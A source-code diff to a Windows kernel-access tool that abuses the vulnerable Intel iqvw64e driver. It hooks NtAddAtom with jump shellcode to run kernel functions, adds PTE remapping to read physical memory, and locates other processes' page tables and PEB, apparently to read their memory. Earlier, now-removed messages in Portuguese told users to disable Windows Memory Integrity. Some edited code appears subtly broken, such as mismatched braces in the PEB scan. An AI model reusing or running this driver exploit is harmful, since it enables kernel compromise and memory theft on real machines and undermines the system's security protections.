@@ -45,11 +45,12 @@ namespace drv {
 IntelNalPrimitive::IntelNalPrimitive() = default;
 
 IntelNalPrimitive::~IntelNalPrimitive() {
+    free_phys_window();
     if (dev_ != INVALID_HANDLE_VALUE) CloseHandle(dev_);
 }
 
 const char* IntelNalPrimitive::name() const {
-    return "Intel iqvw64e / MemCopy+NtAddAtom";
+    return "Intel iqvw64e / PTE-remap";
 }
 
 // ============================================================================
@@ -70,6 +71,29 @@ bool IntelNalPrimitive::mem_copy(std::uint64_t dst, std::uint64_t src, std::uint
                            &buf, sizeof(buf),
                            &buf, sizeof(buf),
                            &returned, nullptr) != 0;
+}
+
+std::optional<std::uint64_t>
+IntelNalPrimitive::get_phys_addr(std::uint64_t va) {
+#ifdef _WIN32
+    if (dev_ == INVALID_HANDLE_VALUE) return std::nullopt;
+
+    GetPhysAddrBuffer buf{};
+    buf.case_number         = nal::CASE_GET_PHYS_ADDR;
+    buf.address_to_translate = va;
+
+    DWORD returned = 0;
+    if (!DeviceIoControl(dev_, nal::IOCTL_CODE,
+                         &buf, sizeof(buf),
+                         &buf, sizeof(buf),
+                         &returned, nullptr))
+        return std::nullopt;
+
+    if (!buf.return_physical_address) return std::nullopt;
+    return buf.return_physical_address;
+#else
+    return std::nullopt;
+#endif
 }
 
 std::optional<std::uint64_t>
@@ -107,15 +131,223 @@ bool IntelNalPrimitive::unmap_io_space(std::uint64_t va, std::uint32_t sz) {
                            &returned, nullptr) != 0;
 }
 
+// ============================================================================
+// PTE remapping — physical memory read without MapIoSpace
+// ============================================================================
+
+bool IntelNalPrimitive::find_pte_base() {
+#ifdef _WIN32
+    // Scan ntoskrnl .text for MiGetPteAddress pattern:
+    //   48 C1 E8 09    shr rax, 9        (or E9 09 for rcx)
+    //   48 B9 xx*8     mov rcx, PTE_BASE (or 48 B8 for rax)
+    //
+    // The 8-byte immediate is PTE_BASE (a canonical kernel address).
+
+    // Read PE header to find .text section
+    std::uint8_t pe_hdr[0x1000];
+    if (!kread(nt_base_, pe_hdr, sizeof(pe_hdr))) {
+        wprintf(L"[NAL]  find_pte_base: cannot read ntoskrnl PE header\n");
+        return false;
+    }
+
+    auto* dos = reinterpret_cast<IMAGE_DOS_HEADER*>(pe_hdr);
+    auto* nt  = reinterpret_cast<IMAGE_NT_HEADERS64*>(pe_hdr + dos->e_lfanew);
+    auto* sec = IMAGE_FIRST_SECTION(nt);
+    std::uint32_t text_rva = 0, text_size = 0;
+    for (int i = 0; i < nt->FileHeader.NumberOfSections; ++i) {
+        if (std::memcmp(sec[i].Name, ".text", 5) == 0) {
+            text_rva  = sec[i].VirtualAddress;
+            text_size = sec[i].Misc; // VirtualSize
+            break;
+        }
+    }
+    if (!text_rva) {
+        wprintf(L"[NAL]  find_pte_base: .text section not found\n");
+        return false;
+    }
+
+    // Scan first 1MB of .text (MiGetPteAddress is typically near the start)
+    std::uint32_t scan_size = (std::min)(text_size, 0x100000u);
+    std::vector<std::uint8_t> code(scan_size);
+    if (!kread(nt_base_ + text_rva, code.data(), scan_size)) {
+        wprintf(L"[NAL]  find_pte_base: cannot read .text section\n");
+        return false;
+    }
+
+    for (std::uint32_t i = 0; i + 16 < scan_size; ++i) {
+        // Look for: shr rax/rcx, 9
+        if (code[i] != 0x48) continue;
+        if (code[i+1] != 0xC1) continue;
+        if (code[i+2] != 0xE8 && code[i+2] != 0xE9) continue;
+        if (code[i+3] != 0x09) continue;
+
+        // Search ahead for mov rcx/rax, imm64 within next 20 bytes
+        for (std::uint32_t j = i + 4; j < i + 24 && j + 10 < scan_size; ++j) {
+            if (code[j] != 0x48) continue;
+            if (code[j+1] != 0xB8 && code[j+1] != 0xB9) continue;
+
+            std::uint64_t candidate = 0;
+            std::memcpy(&candidate, &code[j+2], 8);
+
+            // PTE_BASE is a canonical kernel address (0xFFFF8...)
+            if ((candidate >> 47) != 0x1FFFF) continue;
+            // PTE_BASE is page-aligned
+            if (candidate & 0xFFF) continue;
+
+            wprintf(L"[NAL]  PTE_BASE = 0x%llX (found at .text+0x%X)\n",
+                    (unsigned long long)candidate, i);
+            pte_base_ = candidate;
+            return true;
+        }
+    }
+
+    wprintf(L"[NAL]  find_pte_base: pattern not found in first %u bytes of .text\n", scan_size);
+    return false;
+#else
+    return false;
+#endif
+}
+
+bool IntelNalPrimitive::init_phys_window() {
+#ifdef _WIN32
+    // Allocate window pages for PTE remapping
+    window_base_ = static_cast<std::uint8_t*>(
+        VirtualAlloc(nullptr, kWindowCount * 0x1000,
+                     MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE));
+    if (!window_base_) {
+        wprintf(L"[NAL]  init_phys_window: VirtualAlloc failed\n");
+        return false;
+    }
+
+    // Touch every page to force physical backing
+    for (std::uint32_t i = 0; i < kWindowCount; ++i) {
+        volatile auto* p = window_base_ + i * 0x1000;
+        *p = 0;
+    }
+
+    // Lock pages in RAM so they don't get paged out
+    if (!VirtualLock(window_base_, kWindowCount * 0x1000)) {
+        wprintf(L"[NAL]  init_phys_window: VirtualLock failed (err=%u), continuing...\n",
+                GetLastError());
+        // Not fatal — pages might still work
+    }
+
+    // Allocate storage for original PTEs
+    window_orig_ptes_ = new std::uint64_t[kWindowCount]{};
+
+    // Read and cache original PTEs
+    for (std::uint32_t i = 0; i < kWindowCount; ++i) {
+        std::uint64_t va = reinterpret_cast<std::uint64_t>(window_base_ + i * 0x1000);
+        std::uint64_t pte_va = pte_base_ + ((va >> 12) << 3);
+        if (!kread(pte_va, &window_orig_ptes_[i], 8)) {
+            wprintf(L"[NAL]  init_phys_window: cannot read PTE for window page %u (pte_va=0x%llX)\n",
+                    i, (unsigned long long)pte_va);
+            free_phys_window();
+            return false;
+        }
+    }
+
+    window_idx_ = 0;
+    wprintf(L"[NAL]  PTE window: %u pages at 0x%llX\n",
+            kWindowCount, (unsigned long long)(std::uintptr_t)window_base_);
+    return true;
+#else
+    return false;
+#endif
+}
+
+void IntelNalPrimitive::free_phys_window() {
+#ifdef _WIN32
+    if (window_base_) {
+        // Restore all used PTEs before freeing
+        if (window_orig_ptes_) {
+            for (std::uint32_t i = 0; i < window_idx_ && i < kWindowCount; ++i) {
+                std::uint64_t va = reinterpret_cast<std::uint64_t>(window_base_ + i * 0x1000);
+                std::uint64_t pte_va = pte_base_ + ((va >> 12) << 3);
+                kwrite(pte_va, &window_orig_ptes_[i], 8);
+            }
+        }
+        VirtualUnlock(window_base_, kWindowCount * 0x1000);
+        VirtualFree(window_base_, 0, MEM_RELEASE);
+        window_base_ = nullptr;
+    }
+    delete[] window_orig_ptes_;
+    window_orig_ptes_ = nullptr;
+    window_idx_ = 0;
+#endif
+}
+
+bool IntelNalPrimitive::phys_read_pte(std::uint64_t pa, void* out, std::size_t n) {
+#ifdef _WIN32
+    if (!window_base_ || !pte_base_ || !window_orig_ptes_) return false;
+    if (n > 0x1000) return false;
+
+    // If all window pages consumed, reallocate
+    if (window_idx_ >= kWindowCount) {
+        free_phys_window();
+        if (!init_phys_window()) return false;
+    }
+
+    std::uint32_t idx = window_idx_++;
+    std::uint64_t window_va = reinterpret_cast<std::uint64_t>(window_base_ + idx * 0x1000);
+    std::uint64_t pte_va = pte_base_ + ((window_va >> 12) << 3);
+    std::uint64_t orig_pte = window_orig_ptes_[idx];
+
+    // Build new PTE: keep original flags, change PFN to target
+    std::uint64_t target_pfn = pa >> 12;
+    constexpr std::uint64_t PFN_MASK = 0x000F'FFFF'FFFF'F000ULL;
+    std::uint64_t new_pte = (orig_pte & ~PFN_MASK) | (target_pfn << 12);
+    // Ensure Present + Accessed + Write bits are set
+    new_pte |= 0x63; // Present(1) + Write(2) + Accessed(0x20) + Dirty(0x40)
+
+    // Write modified PTE
+    if (!kwrite(pte_va, &new_pte, 8)) {
+        // Restore original PTE
+        kwrite(pte_va, &orig_pte, 8);
+        return false;
+    }
+
+    // Read target physical page via kernel-mode MemCopy.
+    // The kernel (different PCID from usermode) has no TLB entry for this
+    // window VA, so the hardware page walker loads our modified PTE.
+    std::uint32_t page_offset = static_cast<std::uint32_t>(pa & 0xFFF);
+    bool ok = mem_copy(reinterpret_cast<std::uint64_t>(out),
+                       window_va + page_offset, n);
+
+    // Restore original PTE
+    kwrite(pte_va, &orig_pte, 8);
+
+    return ok;
+#else
+    return false;
+#endif
+}
+
+// phys_read: try PTE remapping first, fall back to MapIoSpace
 bool IntelNalPrimitive::phys_read(std::uint64_t pa, void* out, std::size_t n) {
     if (!n || n > 0x200000) return false;
 
-    auto mapped = map_io_space(pa, static_cast<std::uint32_t>(n));
-    if (!mapped) return false;
+    // Handle reads that cross page boundaries
+    auto* dst = static_cast<std::uint8_t*>(out);
+    std::size_t done = 0;
+    while (done < n) {
+        std::size_t page_remain = 0x1000 - ((pa + done) & 0xFFF);
+        std::size_t chunk = (std::min)(n - done, page_remain);
 
-    bool ok = mem_copy(reinterpret_cast<std::uint64_t>(out), *mapped, n);
-    unmap_io_space(*mapped, static_cast<std::uint32_t>(n));
-    return ok;
+        if (pte_base_) {
+            if (!phys_read_pte(pa + done, dst + done, chunk))
+                return false;
+        } else {
+            // Legacy MapIoSpace fallback
+            auto mapped = map_io_space(pa + done, static_cast<std::uint32_t>(chunk));
+            if (!mapped) return false;
+            bool ok = mem_copy(reinterpret_cast<std::uint64_t>(dst + done), *mapped, chunk);
+            unmap_io_space(*mapped, static_cast<std::uint32_t>(chunk));
+            if (!ok) return false;
+        }
+        done += chunk;
+    }
+    return true;
 }
 
 // ============================================================================
@@ -278,7 +510,7 @@ bool IntelNalPrimitive::detect_eprocess_layout() {
         wprintf(L"[NAL]  EPROCESS offsets: PID=0x%X Links=0x%X\n", off_pid_, off_links_);
         return true;
     }
-    wprintf(L"[NAL]  PID=4 nao encontrado no EPROCESS scan (0x200-0x900)\n");
+    wprintf(L"[NAL]  PID=4 nao encontrado no scan 0x080-0x900\n");
     return false;
 }
 
@@ -289,11 +521,9 @@ bool IntelNalPrimitive::detect_eprocess_layout() {
 bool IntelNalPrimitive::hook_atom(std::uintptr_t target) {
     if (!nt_add_atom_) return false;
 
-    // Save original bytes
     if (!kread(nt_add_atom_, atom_orig_, sizeof(atom_orig_)))
         return false;
 
-    // Build shellcode: mov rax, target; jmp rax  (48 B8 [addr] FF E0)
     std::uint8_t shell[12] = {};
     shell[0] = 0x48;
     shell[1] = 0xB8;
@@ -346,22 +576,53 @@ bool IntelNalPrimitive::init() {
         return false;
     }
 
-    // Test: verify phys_read works (fails if Memory Integrity / HVCI is on)
-    {
+    // Find PTE_BASE from ntoskrnl for PTE remapping
+    if (!find_pte_base()) {
+        wprintf(L"[NAL]  PTE_BASE nao encontrado, tentando MapIoSpace...\n");
+        // Try legacy MapIoSpace as fallback
         std::uint64_t test_pa = 0;
         if (kread(system_eproc_ + kDirTableOff, &test_pa, 8) && test_pa) {
             test_pa &= ~0xFULL;
             std::uint64_t test_val = 0;
             if (!phys_read(test_pa, &test_val, 8)) {
-                wprintf(L"[NAL]  *** phys_read FALHOU! ***\n");
-                wprintf(L"[NAL]  Desabilite 'Integridade de Memoria' nas configuracoes do Windows:\n");
-                wprintf(L"[NAL]  Configuracoes > Seguranca do Windows > Seguranca do dispositivo\n");
-                wprintf(L"[NAL]  > Isolamento de nucleo > Integridade de memoria = Desativado\n");
-                wprintf(L"[NAL]  Reinicie o PC depois de desativar.\n");
-                err_ = L"Integridade de Memoria ativada. Desative em Seguranca do Windows > Isolamento de nucleo.";
+                err_ = L"Nao conseguiu ler memoria fisica. PTE_BASE nao encontrado e MapIoSpace falhou.";
                 return false;
             }
-            wprintf(L"[NAL]  phys_read OK\n");
+            wprintf(L"[NAL]  MapIoSpace fallback OK\n");
+        }
+    } else {
+        // Initialize PTE window pages
+        if (!init_phys_window()) {
+            err_ = L"Falha ao inicializar janela PTE para leitura fisica.";
+            return false;
+        }
+
+        // Verify PTE remapping works
+        std::uint64_t test_pa = 0;
+        if (kread(system_eproc_ + kDirTableOff, &test_pa, 8) && test_pa) {
+            test_pa &= ~0xFULL;
+            std::uint64_t test_val = 0;
+            if (!phys_read(test_pa, &test_val, 8)) {
+                wprintf(L"[NAL]  PTE remap phys_read FALHOU, tentando MapIoSpace...\n");
+                // Fall back to MapIoSpace
+                free_phys_window();
+                pte_base_ = 0;
+                auto mapped = map_io_space(test_pa, 8);
+                if (!mapped) {
+                    err_ = L"Nenhum metodo de leitura fisica funcionou.";
+                    return false;
+                }
+                bool ok = mem_copy(reinterpret_cast<std::uint64_t>(&test_val), *mapped, 8);
+                unmap_io_space(*mapped, 8);
+                if (!ok) {
+                    err_ = L"Nenhum metodo de leitura fisica funcionou.";
+                    return false;
+                }
+                wprintf(L"[NAL]  MapIoSpace fallback OK\n");
+            } else {
+                wprintf(L"[NAL]  PTE remap phys_read OK (val=0x%llX)\n",
+                        (unsigned long long)test_val);
+            }
         }
     }
 
@@ -397,8 +658,6 @@ std::uintptr_t IntelNalPrimitive::kalloc(std::size_t size) {
 #ifdef _WIN32
     if (!hook_atom(alloc_pool_)) return 0;
 
-    // Return type must be uint64_t — NtAddAtom normally returns NTSTATUS (32-bit)
-    // which would truncate the kernel pointer from ExAllocatePoolWithTag.
     using Fn64 = std::uint64_t(NTAPI*)(PVOID, ULONG, PUSHORT);
     auto fn = reinterpret_cast<Fn64>(
         GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtAddAtom"));
@@ -457,9 +716,7 @@ IntelNalPrimitive::get_process_cr3(DWORD pid) {
         if (!kread(eproc + off_pid_, &epid, 8)) break;
 
         if (static_cast<DWORD>(epid) == pid) {
-            // Try UserDirectoryTableBase first (offset 0x280) — needed
-            // when KVAS (Meltdown mitigation) is active, which makes
-            // DirectoryTableBase (0x28) the kernel-only CR3.
+            // Try UserDirectoryTableBase first (offset 0x280)
             std::uint64_t udcr3 = 0;
             if (kread(eproc + 0x280, &udcr3, 8) && udcr3 && (udcr3 & ~0xFULL) != 0) {
                 udcr3 &= ~0xFULL;
@@ -502,38 +759,45 @@ IntelNalPrimitive::get_process_peb(DWORD pid) {
         if (!kread(eproc + off_pid_, &epid, 8)) break;
 
         if (static_cast<DWORD>(epid) == pid) {
-            // Scan EPROCESS for PEB: page-aligned user-mode pointer
-            // Validate by reading PEB.ImageBaseAddress and checking MZ header
-            std::uint8_t buf[0x700]{};
-            if (!kread(eproc + 0x300, buf, sizeof(buf))) break;
+            wprintf(L"[NAL]  Found target EPROCESS at 0x%llX\n", (unsigned long long)eproc);
+
+            constexpr std::uint32_t kScanStart = 0x200;
+            constexpr std::uint32_t kScanSize  = 0xA00;
+            std::uint8_t buf[kScanSize]{};
+            if (!kread(eproc + kScanStart, buf, sizeof(buf))) {
+                wprintf(L"[NAL]  EPROCESS read failed\n");
+                break;
+            }
 
             auto cr3 = get_process_cr3(pid);
             if (!cr3) break;
 
-            for (std::uint32_t off = 0; off < 0x700; off += 8) {
+            int candidates = 0;
+            for (std::uint32_t off = 0; off < kScanSize; off += 8) {
                 std::uint64_t val = 0;
                 std::memcpy(&val, buf + off, 8);
                 // Must be user-mode, page-aligned, not too high
                 if (val < 0x10000 || val >= 0x7FFE00000000ULL || (val & 0xFFF) != 0)
                     continue;
 
-                // Validate: read PEB.ImageBaseAddress (offset 0x10)
-                std::uint64_t img_base = 0;
-                if (!read_process_memory(pid, val + 0x10, &img_base, 8))
-                    continue;
-                if (img_base < 0x10000 || img_base >= 0x7FFFFFFFFFFFULL)
-                    continue;
-
-                // Check MZ header at ImageBaseAddress
-                std::uint16_t mz = 0;
-                if (!read_process_memory(pid, img_base, &mz, 2))
-                    continue;
-                if (mz != 0x5A4D) // 'MZ'
-                    continue;
-
-                wprintf(L"[NAL]  PEB verified at EPROCESS+0x%X = 0x%llX (ImageBase=0x%llX)\n",
-                        0x300 + off, (unsigned long long)val, (unsigned long long)img_base);
-                return val;
+                    std::uint64_t img_base = 0;
+                    bool read_ok = read_process_memory(pid, val + 0x10, &img_base, 8);
+                    if (read_ok && img_base >= 0x10000 && img_base < 0x7FFFFFFFFFFFULL) {
+                        std::uint16_t mz = 0;
+                        bool mz_ok = read_process_memory(pid, img_base, &mz, 2);
+                        if (mz_ok && mz == 0x5A4D) {
+                            wprintf(L" -> ImageBase=0x%llX MZ OK!\n", (unsigned long long)img_base);
+                            return val;
+                        }
+                        wprintf(L" -> ImageBase=0x%llX mz=%04X\n",
+                                (unsigned long long)img_base, (unsigned)mz);
+                    } else {
+                        wprintf(L" -> read_img %s base=0x%llX\n",
+                                read_ok ? L"range_fail" : L"FAIL",
+                                (unsigned long long)img_base);
+                    }
+                    ++candidates;
+                }
             }
             wprintf(L"[NAL]  PEB not found in EPROCESS scan\n");
             break;
